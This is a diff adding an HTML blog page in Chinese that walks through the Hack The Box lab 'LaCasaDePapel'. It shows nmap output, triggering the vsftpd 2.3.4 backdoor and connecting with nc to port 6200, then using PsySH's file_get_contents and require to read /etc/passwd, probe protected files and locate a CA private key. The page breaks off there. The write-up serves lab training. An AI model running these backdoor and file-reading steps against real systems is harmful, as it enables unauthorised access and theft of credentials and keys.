@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介靶机状态: rooted.">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB Linux LaCasaDePapel">
+<meta property="og:url" content="https://owefsad.github.io/HTB-linux-LaCasaDePapel.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介靶机状态: rooted.">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2019-07-04T14:07:26.000Z">
+<meta property="article:modified_time" content="2026-12-02T14:01:51.812Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="LFI">
+<meta property="article:tag" content="ssl">
+<meta property="article:tag" content="psysh">
+<meta property="article:tag" content="php_function">
+<meta property="article:tag" content="symblink">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-linux-LaCasaDePapel.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-linux-LaCasaDePapel.html","path":"HTB-linux-LaCasaDePapel.html","title":"HTB Linux LaCasaDePapel"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB Linux LaCasaDePapel | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#nmap"><span class="nav-number">1.0.1.</span> <span class="nav-text">nmap</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#ftp-backdoor"><span class="nav-number">1.0.2.</span> <span class="nav-text">ftp backdoor</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#read-ca-key"><span class="nav-number">1.0.3.</span> <span class="nav-text">read ca.key</span></a></li></ol></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-linux-LaCasaDePapel.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB Linux LaCasaDePapel | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB Linux LaCasaDePapel
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-07-04 22:07:26" itemprop="dateCreated datePublished" datetime="2019-07-04T22:07:26+08:00">2019-07-04</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>靶机状态: rooted.</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><ul>
+<li>nmap&amp;&amp;vsftpd&amp;&amp;backdoor</li>
+<li>Client Authentication Certificate</li>
+<li>Symblink</li>
+</ul>
+<blockquote>
+<p>nmap&amp;&amp;vsftpd&amp;&amp;backdoor</p>
+</blockquote>
+<p>nmap扫描端口，发现vsftpd、OpenSSH、Nodejs；起初一位是vsftpd后门+nodejs deserialize RCE 实现getshell；结果大相径庭。</p>
+<h4 id="nmap"><a href="#nmap" class="headerlink" title="nmap"></a>nmap</h4><p>info: </p>
+<ul>
+<li>vsftpd 2.3.4 backdoor</li>
+<li>OpenSSH 7.9</li>
+<li>Node.js(80, 443)</li>
+<li>SSL(ssl-cert: Subject: commonName&#x3D;lacasadepapel.htb&#x2F;organizationName&#x3D;La Casa De Papel)</li>
+</ul>
+<figure class="highlight dart"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><span class="line"># <span class="title class_">Nmap</span> <span class="number">7.70</span> scan initiated <span class="title class_">Sun</span> <span class="title class_">Jun</span> <span class="number">23</span> <span class="number">17</span>:<span class="number">41</span>:<span class="number">20</span> <span class="number">2019</span> <span class="keyword">as</span>: nmap -sC -sV -oA <span class="title class_">LaCasaDePapel</span> <span class="number">10.10</span>.<span class="number">10.131</span></span><br><span class="line"><span class="title class_">Nmap</span> scan report <span class="keyword">for</span> <span class="number">10.10</span>.<span class="number">10.131</span></span><br><span class="line"><span class="title class_">Host</span> <span class="keyword">is</span> up (<span class="number">0</span>.48s latency).</span><br><span class="line"><span class="title class_">Not</span> shown: <span class="number">996</span> closed ports</span><br><span class="line">PORT    STATE SERVICE  VERSION</span><br><span class="line"><span class="number">21</span>/tcp  open  ftp      vsftpd <span class="number">2.3</span>.<span class="number">4</span></span><br><span class="line"><span class="number">22</span>/tcp  open  ssh      <span class="title class_">OpenSSH</span> <span class="number">7.9</span> (protocol <span class="number">2.0</span>)</span><br><span class="line">| ssh-hostkey:</span><br><span class="line">|   <span class="number">2048</span> <span class="number">03</span>:e1:c2:c9:<span class="number">79</span>:1c:a6:6b:<span class="number">51</span>:<span class="number">34</span>:8d:7a:c3:c7:c8:<span class="number">50</span> (RSA)</span><br><span class="line">|   <span class="number">256</span> <span class="number">41</span>:e4:<span class="number">95</span>:a3:<span class="number">39</span>:0b:<span class="number">25</span>:f9:da:de:be:6a:dc:<span class="number">59</span>:<span class="number">48</span>:6d (ECDSA)</span><br><span class="line">|_  <span class="number">256</span> <span class="number">30</span>:0b:c6:<span class="number">66</span>:2b:8f:5e:4f:<span class="number">26</span>:<span class="number">28</span>:<span class="number">75</span>:0e:f5:b1:<span class="number">71</span>:e4 (<span class="title class_">ED25519</span>)</span><br><span class="line"><span class="number">80</span>/tcp  open  http     <span class="title class_">Node</span>.js (<span class="title class_">Express</span> middleware)</span><br><span class="line">|_http-title: <span class="title class_">La</span> <span class="title class_">Casa</span> <span class="title class_">De</span> <span class="title class_">Papel</span></span><br><span class="line"><span class="number">443</span>/tcp open  ssl/http <span class="title class_">Node</span>.js <span class="title class_">Express</span> framework</span><br><span class="line">| http-auth:</span><br><span class="line">| HTTP/<span class="number">1.1</span> <span class="number">401</span> <span class="title class_">Unauthorized</span>\x0D</span><br><span class="line">|_  <span class="title class_">Server</span> returned status <span class="number">401</span> but no WWW-<span class="title class_">Authenticate</span> header.</span><br><span class="line">| ssl-cert: <span class="title class_">Subject</span>: commonName=lacasadepapel.htb/organizationName=<span class="title class_">La</span> <span class="title class_">Casa</span> <span class="title class_">De</span> <span class="title class_">Papel</span></span><br><span class="line">| <span class="title class_">Not</span> valid before: <span class="number">2019</span>-<span class="number">01</span>-27T08:<span class="number">35</span>:<span class="number">30</span></span><br><span class="line">|<span class="title class_">_Not</span> valid after:  <span class="number">2029</span>-<span class="number">01</span>-24T08:<span class="number">35</span>:<span class="number">30</span></span><br><span class="line">|_ssl-date: TLS randomness does not represent time</span><br><span class="line">| tls-alpn:</span><br><span class="line">|_  http/<span class="number">1.1</span></span><br><span class="line">| tls-nextprotoneg:</span><br><span class="line">|   http/<span class="number">1.1</span></span><br><span class="line">|_  http/<span class="number">1.0</span></span><br><span class="line"><span class="title class_">Service</span> <span class="title class_">Info</span>: OS: <span class="title class_">Unix</span></span><br><span class="line"></span><br><span class="line"><span class="title class_">Service</span> detection performed. <span class="title class_">Please</span> report any incorrect results at https:<span class="comment">//nmap.org/submit/ .</span></span><br><span class="line"># <span class="title class_">Nmap</span> done at <span class="title class_">Sun</span> <span class="title class_">Jun</span> <span class="number">23</span> <span class="number">17</span>:<span class="number">44</span>:<span class="number">43</span> <span class="number">2019</span> -- <span class="number">1</span> IP address (<span class="number">1</span> host up) scanned <span class="keyword">in</span> <span class="number">203.65</span> seconds</span><br></pre></td></tr></table></figure>
+
+<h4 id="ftp-backdoor"><a href="#ftp-backdoor" class="headerlink" title="ftp backdoor"></a>ftp backdoor</h4><figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">$ ftp 10.10.10.131</span><br><span class="line">Connected to 10.10.10.131.</span><br><span class="line">220 (vsFTPd 2.3.4)</span><br><span class="line">Name (10.10.10.131:owefsad): owefsad:)</span><br><span class="line">331 Please specify the password.</span><br><span class="line">Password:&lt;enter anything and <span class="built_in">type</span> enter&gt;</span><br><span class="line"></span><br><span class="line"><span class="comment"># get the backdoor</span></span><br><span class="line">$ nc 10.10.10.131 6200</span><br><span class="line">Psy Shell v0.9.9 (PHP 7.2.10 — cli) by Justin Hileman</span><br></pre></td></tr></table></figure>
+
+<p>psysh简介：</p>
+<p>psy利用：<br>通过help列命令，查看命令的功能和用法；结合ls查看当前的变量和环境信息；然后借助PHP function读取文件内容获取服务器端https证书私钥。</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">ls -la</span><br><span class="line">Variables:</span><br><span class="line">  <span class="variable">$tokyo</span>     Tokyo &#123;<span class="comment">#2307&#125;</span></span><br><span class="line">  <span class="variable">$_</span>         <span class="literal">null</span></span><br><span class="line">  <span class="variable">$_e</span>        Symfony\Component\Console\<span class="built_in">Exception</span>\<span class="built_in">RuntimeException</span> &#123;<span class="comment">#2316 …3&#125;</span></span><br><span class="line">  <span class="variable">$__class</span>   <span class="string">&quot;Tokyo&quot;</span></span><br><span class="line">  <span class="variable">$__file</span>    <span class="string">&quot;/home/dali/.config/psysh/tokyo.php&quot;</span></span><br><span class="line">  <span class="variable">$__line</span>    <span class="number">2</span></span><br><span class="line">  <span class="variable">$__dir</span>     <span class="string">&quot;/home/dali/.config/psysh&quot;</span></span><br></pre></td></tr></table></figure>
+<!--
+中间尝试数据记录:
+wtf -a
+--
+ 0:  () at phar:///usr/bin/psysh/src/Command/ReflectingCommand.php:160
+ 1:  Psy\Command\ReflectingCommand->resolveCode() at phar:///usr/bin/psysh/src/Command/DumpCommand.php:73
+ 2:  Psy\Command\DumpCommand->execute() at phar:///usr/bin/psysh/vendor/symfony/console/Command/Command.php:264
+ 3:  Symfony\Component\Console\Command\Command->run() at phar:///usr/bin/psysh/src/Shell.php:803
+ 4:  Psy\Shell->runCommand() at phar:///usr/bin/psysh/src/Shell.php:405
+ 5:  Psy\Shell->getInput() at phar:///usr/bin/psysh/src/ExecutionLoopClosure.php:40
+ 6:  Psy\{closure}() at phar:///usr/bin/psysh/src/ExecutionClosure.php:101
+ 7:  Psy\ExecutionClosure->execute() at phar:///usr/bin/psysh/src/ExecutionLoop.php:33
+ 8:  Psy\ExecutionLoop->run() at phar:///usr/bin/psysh/src/Shell.php:351
+ 9:  Psy\Shell->doRun() at phar:///usr/bin/psysh/vendor/symfony/console/Application.php:130
+10:  Symfony\Component\Console\Application->run() at phar:///usr/bin/psysh/src/Shell.php:316
+11:  Psy\Shell->run() at phar:///usr/bin/psysh/src/functions.php:346
+12:  Psy\{closure}() at usr/bin/psysh:145
+-->
+
+<p>通过php函数file_get_contents读取文件内容（”echo file_get_contents(“&#x2F;etc&#x2F;passwd”);”），之后发现require函数可用；通过用require包含本地文件<code>require(&quot;/etc/passwd&quot;)</code>，读取用户信息: root、operator、postgres、dali、berlin、professor;</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br></pre></td><td class="code"><pre><span class="line">require(<span class="string">&quot;/etc/passwd&quot;</span>)</span><br><span class="line">root:x:0:0:root:/root:/bin/ash</span><br><span class="line">bin:x:1:1:bin:/bin:/sbin/nologin</span><br><span class="line">daemon:x:2:2:daemon:/sbin:/sbin/nologin</span><br><span class="line">adm:x:3:4:adm:/var/adm:/sbin/nologin</span><br><span class="line">lp:x:4:7:lp:/var/spool/lpd:/sbin/nologin</span><br><span class="line"><span class="built_in">sync</span>:x:5:0:<span class="built_in">sync</span>:/sbin:/bin/sync</span><br><span class="line">shutdown:x:6:0:shutdown:/sbin:/sbin/shutdown</span><br><span class="line">halt:x:7:0:halt:/sbin:/sbin/halt</span><br><span class="line">mail:x:8:12:mail:/var/spool/mail:/sbin/nologin</span><br><span class="line">news:x:9:13:news:/usr/lib/news:/sbin/nologin</span><br><span class="line">uucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin</span><br><span class="line">operator:x:11:0:operator:/root:/bin/sh</span><br><span class="line">man:x:13:15:man:/usr/man:/sbin/nologin</span><br><span class="line">postmaster:x:14:12:postmaster:/var/spool/mail:/sbin/nologin</span><br><span class="line">cron:x:16:16:cron:/var/spool/cron:/sbin/nologin</span><br><span class="line">ftp:x:21:21::/var/lib/ftp:/sbin/nologin</span><br><span class="line">sshd:x:22:22:sshd:/dev/null:/sbin/nologin</span><br><span class="line">at:x:25:25:at:/var/spool/cron/atjobs:/sbin/nologin</span><br><span class="line">squid:x:31:31:Squid:/var/cache/squid:/sbin/nologin</span><br><span class="line">xfs:x:33:33:X Font Server:/etc/X11/fs:/sbin/nologin</span><br><span class="line">games:x:35:35:games:/usr/games:/sbin/nologin</span><br><span class="line">postgres:x:70:70::/var/lib/postgresql:/bin/sh</span><br><span class="line">cyrus:x:85:12::/usr/cyrus:/sbin/nologin</span><br><span class="line">vpopmail:x:89:89::/var/vpopmail:/sbin/nologin</span><br><span class="line">ntp:x:123:123:NTP:/var/empty:/sbin/nologin</span><br><span class="line">smmsp:x:209:209:smmsp:/var/spool/mqueue:/sbin/nologin</span><br><span class="line">guest:x:405:100:guest:/dev/null:/sbin/nologin</span><br><span class="line">nobody:x:65534:65534:nobody:/:/sbin/nologin</span><br><span class="line">chrony:x:100:101:chrony:/var/log/chrony:/sbin/nologin</span><br><span class="line">dali:x:1000:1000:dali,,,:/home/dali:/usr/bin/psysh</span><br><span class="line">berlin:x:1001:1001:berlin,,,:/home/berlin:/bin/ash</span><br><span class="line">professor:x:1002:1002:professor,,,:/home/professor:/bin/ash</span><br><span class="line">vsftp:x:101:21:vsftp:/var/lib/ftp:/sbin/nologin</span><br><span class="line">memcached:x:102:102:memcached:/home/memcached:/sbin/nologin</span><br></pre></td></tr></table></figure>
+
+<p>通过require读取&#x2F;etc&#x2F;shadow文件和读取&#x2F;etc&#x2F;owef文件做测试发现, 如果reqiire的返回结果是没有权限, 说明文件存在但是当前用户没有查看权限; 如果返回Fail opening, 说明文件不存在; 如下:</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 读取存在的文件</span></span><br><span class="line">require(<span class="string">&quot;/home/berlin/user.txt&quot;</span>)</span><br><span class="line">PHP Warning:  Uncaught Psy\Exception\ErrorException: PHP Warning:  require(/home/berlin/user.txt): failed to open stream: Permission denied <span class="keyword">in</span> phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : <span class="built_in">eval</span>()<span class="string">&#x27;d code on line 1 in phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : eval()&#x27;</span>d code:1</span><br><span class="line">Stack trace:</span><br><span class="line"><span class="comment">#0 phar:///usr/bin/psysh/src/Shell.php(1130): Psy\Exception\ErrorException::throwException(2, &#x27;require(/home/b...&#x27;, &#x27;phar:///usr/bin...&#x27;, 1)</span></span><br><span class="line"><span class="comment">#1 phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : eval()&#x27;d code(1): Psy\Shell-&gt;handleError(2, &#x27;require(/home/b...&#x27;, &#x27;phar:///usr/bin...&#x27;, 1, Array)</span></span><br><span class="line"><span class="comment">#2 phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : eval()&#x27;d code(1): require()</span></span><br><span class="line"><span class="comment">#3 phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55): eval()</span></span><br><span class="line"><span class="comment">#4 phar:///usr/bin/psysh/src/ExecutionClosure.php(101): Psy\&#123;closure&#125;()</span></span><br><span class="line"><span class="comment">#5 phar:///usr/bin/psysh/src/ExecutionLoop.php(33): Psy\ExecutionClosure-&gt;execute()</span></span><br><span class="line"><span class="comment">#6 phar:///usr/bin/psysh/src/Shell.php(351): Psy\ExecutionLoop-&gt;run(Object(Psy\Shell))</span></span><br><span class="line"><span class="comment">#7 phar:///usr/bin/psysh/vend in phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : eval()&#x27;d code on line 1</span></span><br><span class="line">PHP Fatal error:  Unknown: Failed opening required <span class="string">&#x27;/home/berlin/user.txt&#x27;</span> (include_path=<span class="string">&#x27;.:/usr/share/php7&#x27;</span>) <span class="keyword">in</span> phar:///usr/bin/psysh/src/ExecutionLoopClosure.php(55) : <span class="built_in">eval</span>()<span class="string">&#x27;d code on line 1</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 读取不存在的文件</span></span><br><span class="line"><span class="string">require(&quot;/home/berlin/a.txt&quot;)</span></span><br><span class="line"><span class="string">PHP Fatal error:  Failed opening required &#x27;</span>/home/berlin/a.txt<span class="string">&#x27; in Psy Shell code on line 1</span></span><br></pre></td></tr></table></figure>
+
+<p>于是, 在berlin用户的home目录中找到user.txt, 尝试逃逸psy shell然后提权至其他berlin用户读取user.txt结果失败；</p>
+<blockquote>
+<p>Client Authentication Certificate</p>
+</blockquote>
+<p>访问https时，页面返回证书错误的信息，结合上一步中找到的psy读取文件，从nairobi的home目录中读取到ca.key，利用服务器端私钥创建客户端证书访问https，利用https的LFI读取nairobi用户的ssh key；利用nairobi的ssh登陆professor用户。</p>
+<h4 id="read-ca-key"><a href="#read-ca-key" class="headerlink" title="read ca.key"></a>read ca.key</h4><p>由于上一步信息收集不到位，因此这里又重新收集了一遍信息，通过<code>ls -la</code>查看当前环境信息和变量信息之后，利用file_get_contents函数读取“&#x2F;home&#x2F;dali&#x2F;.config&#x2F;psysh&#x2F;tokyo.php”文件内容，从文件中获取到创建客户端证书的代码和服务器端key：</p>
+<p>php file_get_contents()函数读取”&#x2F;home&#x2F;dali&#x2F;.config&#x2F;psysh&#x2F;tokyo.php”文件内容，如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Tokyo</span> </span>&#123;</span><br><span class="line">	<span class="keyword">private</span> <span class="function"><span class="keyword">function</span> <span class="title">sign</span>(<span class="params"><span class="variable">$caCert</span>,<span class="variable">$userCsr</span></span>) </span>&#123;</span><br><span class="line">		<span class="variable">$caKey</span> = <span class="title function_ invoke__">file_get_contents</span>(<span class="string">&#x27;/home/nairobi/ca.key&#x27;</span>);</span><br><span class="line">		<span class="variable">$userCert</span> = <span class="title function_ invoke__">openssl_csr_sign</span>(<span class="variable">$userCsr</span>, <span class="variable">$caCert</span>, <span class="variable">$caKey</span>, <span class="number">365</span>, [<span class="string">&#x27;digest_alg&#x27;</span>=&gt;<span class="string">&#x27;sha256&#x27;</span>]);</span><br><span class="line">		<span class="title function_ invoke__">openssl_x509_export</span>(<span class="variable">$userCert</span>, <span class="variable">$userCertOut</span>);</span><br><span class="line">		<span class="keyword">return</span> <span class="variable">$userCertOut</span>;</span><br><span class="line">	&#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$tokyo</span> = <span class="keyword">new</span> <span class="title class_">Tokyo</span>;</span><br></pre></td></tr></table></figure>
+
+<p>分析Tokyo类可知，该类用于通过服务器端证书文件和证书公钥创建客户端证书的；于是，先利用file_get_contents函数读取ca.key文件的内容： </p>
